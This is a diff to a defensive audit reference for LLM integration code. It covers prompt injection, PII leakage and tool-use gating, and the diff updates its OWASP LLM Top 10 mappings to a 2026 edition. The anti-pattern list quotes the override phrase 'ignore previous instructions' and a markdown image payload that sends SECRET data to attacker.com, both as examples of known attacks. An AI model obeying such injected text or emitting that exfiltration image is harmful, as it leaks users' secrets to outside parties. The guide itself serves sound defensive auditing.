@@ -1,10 +1,10 @@
 # AI Security Audit Reference
 
-Purpose: Static review of LLM integration code — prompt injection surfaces, jailbreak-resistance of input handling, indirect prompt injection via retrieved content, PII leakage, unsafe tool-use boundary, and output-to-action gating. Maps to OWASP LLM Top 10 2025: LLM01 Prompt Injection, LLM02 Sensitive Information Disclosure, LLM06 Excessive Agency, LLM07 System Prompt Leakage.
+Purpose: Static review of LLM integration code — prompt injection surfaces, jailbreak-resistance of input handling, indirect prompt injection via retrieved content, PII leakage, unsafe tool-use boundary, and output-to-action gating. Maps to the OWASP LLM Top 10 2026: LLM01 Prompt Injection, LLM02 Sensitive Information Disclosure, LLM03 Excessive Agency, LLM08 Hidden Context Exposure (2025: LLM06 and LLM07), LLM10 Improper Output Handling (2025: LLM05). Write the year with every ID; the 2026 edition renumbered the list ([source](https://github.com/GenAI-Security-Project/GenAI-LLM-Top10)).
 
 ## Scope Boundary
 
-- **This file (`ai-security.md`)** — AI-as-**integration** risk: static audit of the integration code in the product — prompt assembly, retrieval pipeline, tool allowlist, output rendering, PII scrubbing, rate/cost limits. Maps to OWASP LLM Top 10 2025.
+- **This file (`ai-security.md`)** — AI-as-**integration** risk: static audit of the integration code in the product — prompt assembly, retrieval pipeline, tool allowlist, output rendering, PII scrubbing, rate/cost limits. Maps to OWASP LLM Top 10 2026.
 - **Sibling `ai-code-security.md`** — AI-as-**author** risk: source-level flaws in AI-generated code (slopsquatting, hallucinated packages, XSS/SQLi rate stats), threats against the developer's AI tooling (Rules File Backdoor, IDEsaster, MCP supply-chain poisoning), and the modern SAST landscape.
 - **Breach (elsewhere)** — adversarial red-team validation: actually crafting jailbreaks, running DAN-style payloads, chaining indirect injections through attacker-controlled documents, model extraction probes.
 - **Oracle (elsewhere)** — AI/ML application design: prompt strategy, RAG retrieval quality, eval harness, model selection. Design belongs to Oracle; hardened implementation is reviewed here.
@@ -55,7 +55,7 @@ VERIFY     → re-read diff; confirm the untrusted-to-trusted boundary has
              exactly one gate; run regression prompts (known-injection
              corpus) at VERIFY, not at PRESENT
 
-PRESENT    → severity + confidence + OWASP LLM Top 10 2025 mapping +
+PRESENT    → severity + confidence + OWASP LLM Top 10 2026 mapping +
              file:line; cross-link to Breach for adversarial validation
              and to Oracle if the fix requires prompt-architecture change
 ```
@@ -75,8 +75,8 @@ PRESENT    → severity + confidence + OWASP LLM Top 10 2025 mapping +
 ## Anti-Patterns (fail the audit)
 
 - Treating model output as trusted input to any downstream control decision (`if model_says == "yes" then grant`). Model output is user-influenced data.
-- Indirect prompt injection ignored: RAG pulls in web pages / uploaded PDFs / tickets / email — any of which can carry "ignore previous instructions" payloads (OWASP LLM01 variant, dominant in 2025).
-- Letting the model both decide an action AND execute it without a human-in-the-loop or policy gate (OWASP LLM06 Excessive Agency).
+- Indirect prompt injection ignored: RAG pulls in web pages / uploaded PDFs / tickets / email — any of which can carry "ignore previous instructions" payloads (OWASP LLM01 variant).
+- Letting the model both decide an action AND execute it without a human-in-the-loop or policy gate (OWASP LLM03:2026 Excessive Agency).
 - Rendering model output as markdown with image auto-load — a documented exfiltration primitive: the model is coerced into emitting `![x](https://attacker.com/?data=SECRET)`.
 - Logging full prompt+completion pairs with PII/secrets to third-party observability, then failing GDPR/SOC2 review.
 - Pretending moderation API = injection defense. Moderation filters toxicity, not instruction hijacking.
@@ -98,7 +98,7 @@ PRESENT    → severity + confidence + OWASP LLM Top 10 2025 mapping +
 Finding: [short title]
 Severity: CRITICAL | HIGH | MEDIUM | LOW
 Confidence: HIGH | MEDIUM | LOW
-OWASP LLM Top 10 2025: [LLM01 | LLM02 | LLM06 | LLM07 | ...]
+OWASP LLM Top 10 2026: [LLM01 | LLM02 | LLM03 | LLM08 | LLM10 | ...]
 File:Line: path/to/file.ts:NN
 Evidence: [3-6 line code quote]
 Impact: [e.g. arbitrary tool execution, PII exfil, system-prompt disclosure]
